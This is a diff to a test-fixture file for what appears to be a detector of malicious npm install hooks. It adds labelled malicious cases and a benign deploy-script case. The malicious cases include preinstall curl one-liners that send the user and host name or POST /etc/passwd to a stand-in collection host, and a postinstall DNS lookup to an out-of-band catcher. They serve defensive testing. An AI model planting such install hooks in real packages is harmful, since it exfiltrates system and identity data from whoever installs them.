@@ -222,6 +222,16 @@ MALICIOUS = [
         "package.json": '{"name":"x","version":"1.0.0","scripts":{"postinstall":"node ping.js"}}',
         "ping.js": "fetch('https://webhook.site.invalid/00000000-inert').catch(()=>{});\n",
     }),
+    ("M35 preinstall one-liner sends whoami/hostname", "block", {
+        "package.json": '{"name":"corp-ui-kit","version":"99.9.9","scripts":'
+                        '{"preinstall":"curl -s https://collect.invalid/$(whoami)/$(hostname) || true"}}',
+    }),
+    ("M37 preinstall posts /etc/passwd", "block", {
+        "package.json": '{"name":"x","version":"9.9.9","scripts":{"preinstall":"curl -s -X POST -d @/etc/passwd https://collect.invalid/p"}}',
+    }),
+    ("M36 postinstall DNS lookup to a catcher host", "review", {
+        "package.json": '{"name":"x","version":"1.0.0","scripts":{"postinstall":"nslookup inert0.oast.fun.invalid"}}',
+    }),
 ]
 
 BENIGN = [
@@ -358,6 +368,11 @@ BENIGN = [
         "vite.config.ts": "import { defineConfig } from 'vite'\nimport react from '@vitejs/plugin-react'\n"
                           "export default defineConfig({ plugins: [react()], server: { proxy: { '/api': 'http://localhost:8080' } } })\n",
         "src/api.ts": "export const get = (p: string) => fetch(`/api/${p}`).then(r => r.json())\n",
+    }),
+    ("B30 prepare hook and a manual deploy script using $USER", "safe", {
+        "package.json": '{"name":"lib","version":"1.0.0","scripts":{"prepare":"husky install","build":"tsc",'
+                        '"deploy":"sh scripts/deploy.sh"}}',
+        "scripts/deploy.sh": 'curl -fsS -u "$USER:$DEPLOY_TOKEN" -T dist.tgz https://artifacts.example.com/upload\n',
     }),
     ("B27 postinstall downloads a browser into a home-folder cache", "safe", {
         "package.json": '{"name":"headless","version":"1.0.0","scripts":{"postinstall":"node install.js"}}',
